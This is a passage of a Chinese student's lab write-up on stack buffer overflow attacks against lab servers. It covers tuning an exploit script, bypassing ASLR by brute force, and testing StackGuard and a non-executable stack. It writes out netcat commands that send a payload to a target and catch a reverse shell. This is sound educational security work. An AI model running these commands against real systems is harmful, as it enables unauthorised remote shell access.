+<p>（4）根据task 中的要求，为了获得权限，首先确定反弹shell 的ip：</p>
+<figure><img src="/assets/netsec/bof-018.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>使用ipconfig 命令可以看到反弹shell 的ip 为10.9.0.1。</p>
+<p>（5）进行修改exploit.py 文件中的shellcode 变量：</p>
+<figure><img src="/assets/netsec/bof-019.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（6）在另一个终端中运行nc -lnv 9090 命令监听9090 端口，并运行exploit.py 文件，将badfile 发送给服务器：</p>
+<figure><img src="/assets/netsec/bof-020.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（7）可以看到，在服务器中显示连接成功</p>
+<figure><img src="/assets/netsec/bof-021.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（8）同时在另一个终端监听的9090 端口，也显示反弹shell 成功了：</p>
+<figure><img src="/assets/netsec/bof-022.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<h4>Task3: Level-2 Attack:</h4>
+<p>（1）先测试目标服务器和端口是否连通：</p>
+<figure><img src="/assets/netsec/bof-023.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到服务器和端口正常连通，并且返回buffer address=0xffffcf68。</p>
+<p>（2）修改exploit.py 文件，添加循环：</p>
+<figure><img src="/assets/netsec/bof-024.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>修改ret 的值，并添加有关offset 的循环。</p>
+<p>（3）运行exploit.py 文件，并执行cat badfile | nc 10.9.0.6 9090 语句：</p>
+<figure><img src="/assets/netsec/bof-025.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-026.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到server 中得到返回，说明溢出攻击成功。</p>
+<p>（4）修改exploit.py 中的shellcode 变量，将发送给10.9.0.6 的内容，返回给10.9.0.1，实现反弹shell:</p>
+<figure><img src="/assets/netsec/bof-027.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（5）在另一个终端监听9090 端口，不能干运行exploit.py 文件，并将badfile发送给服务器：</p>
+<figure><img src="/assets/netsec/bof-028.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，服务器中显示连接成功。</p>
+<figure><img src="/assets/netsec/bof-029.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>在另一个终端中监听的9090 端口，也是显示反弹shell 成功。</p>
+<h4>Task4: Level-3 Attack:</h4>
+<p>（1）先测试目标服务器和端口是否连通：</p>
+<figure><img src="/assets/netsec/bof-030.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到服务器和端口正常连通，并且返回buffer address 和rbp。</p>
+<p>（2）复制shellcode_64.py 中的shellcode 变量作为exploit.py 文件中的shellcode 变量：</p>
+<figure><img src="/assets/netsec/bof-031.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（3）修改start 的值为0，修改ret 的值为buffer address，修改offset 变量的值为rbp-buffer address+8，并修改content 变量，将4 修改为8：</p>
+<figure><img src="/assets/netsec/bof-032.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（4）执行exploit.py 文件，并执行cat badfile | nc 10.9.0.7 9090 语句：</p>
+<figure><img src="/assets/netsec/bof-033.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-034.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>在server 中得到返回，说明溢出攻击成功。</p>
+<p>（5）为了获得权限，与之前类似，先修改shellcode 变量：</p>
+<figure><img src="/assets/netsec/bof-035.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（6）然后执行exploit.py 文件，并执行cat badfile | nc 10.9.0.7 9090 语句，并在另一个终端监听9090 端口：</p>
+<figure><img src="/assets/netsec/bof-036.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，服务器中显示连接成功。</p>
+<figure><img src="/assets/netsec/bof-037.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>在另一个终端中监听的9090 端口，也显示反弹shell 成功了。</p>
+<h4>Task5: Level-4 Attack:</h4>
+<p>（1）先测试目标服务器和端口是否连通：</p>
+<figure><img src="/assets/netsec/bof-038.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到服务器和端口正常连通，并且返回buffer address 和rbp。对比前一个实验，这个实验的rbp 和buffer address 之间的间隔变小了，如果将ret的值设为RBP+n,n 是【1184,1424】之间的值，取n=1200，就能实现缓冲区溢出攻击。</p>
+<p>（2）修改start 的值为517-len（shellcode），修改ret 的值为rbp+1200，修改offset 的值为rbp-buffer address+8:</p>
+<figure><img src="/assets/netsec/bof-039.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（3）执行exploit.py 文件，并执行cat badfile | nc 10.9.0.8 9090 语句：</p>
+<figure><img src="/assets/netsec/bof-040.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-041.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，在server 中得到返回，所以说明溢出攻击成功。</p>
+<p>（4）然后是获取权限，与之前一样，先修改exploit.py 中的shellcode 变量，并同样运行expolit.py 文件，将badfile 发送给服务器，并在另一个终端监听9090端口：</p>
+<figure><img src="/assets/netsec/bof-042.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-043.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，在服务器中显示连接成功。</p>
+<figure><img src="/assets/netsec/bof-044.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>在另一个终端监听的9090 端口，也显示反弹shell 成功了。</p>
+<h4>Task6: Level-4 Attack:</h4>
+<p>（1）打开ALSR（地址空间随机化）：</p>
+<figure><img src="/assets/netsec/bof-045.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（2）分别执行两次对服务器10.9.0.5 和·10.9.0.7 的连接：</p>
+<figure><img src="/assets/netsec/bof-046.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-047.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-048.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>根据结果可以看到，无论是32 位还是64 位，每次返回的地址都不相同。</p>
+<p>（4）使用Level-1 反弹shell 的exploit.py 代码：</p>
+<figure><img src="/assets/netsec/bof-049.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（5）在另一个终端进行9090 端口的监听，并执行爆破命令：</p>
+<figure><img src="/assets/netsec/bof-050.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-051.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-052.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>如图，这是在进行爆破。</p>
+<figure><img src="/assets/netsec/bof-053.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>如图，这是在服务器中的显示。</p>
+<figure><img src="/assets/netsec/bof-054.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>在监听的9090 端口也显示反弹shell 成功。</p>
+<h4>Task7: Level-4 Attack: Experimenting with Other Countermeasures</h4>
+<p>（1）进入server-code 目录，删除编译过的文件：</p>
+<figure><img src="/assets/netsec/bof-055.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（2）编辑Makefile 文件，删除-fno-stack-protector 选项，并重新进行编译：</p>
+<figure><img src="/assets/netsec/bof-056.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-057.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>如图是重新编译得到的结果。</p>
+<p>（3）使用badfile 作为stack-L1 的输入：</p>
+<figure><img src="/assets/netsec/bof-058.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>程序执行失败，说明StackGuard 保护机制已经开启。</p>
+<p>（4）进入shellcode 文件夹，编辑Makefile 文件，删除-z execstack 选项，再重新编译一下：</p>
+<figure><img src="/assets/netsec/bof-059.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-060.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，两个输出都无法正常输出，说明栈不可执行。</p>
+<h3 id="bof-summary">3 实验总结</h3>
+<p>通过本次实验，我们通过实践深入了解了缓冲区溢出漏洞，缓冲区溢出被定义为程序尝试向缓冲区边界之外写入数据的情况。恶意用户可利用此漏洞改变程序的控制流，从而导致恶意代码的执行，并且学习了如何在攻击中利用该漏洞。</p>
+<p>通过实验进行操作，对于我们这方面的理论学习也是有很大的帮助。</p>
+</section>
+</main></div><footer>© Akun 的主页 · 学习笔记</footer></body></html>
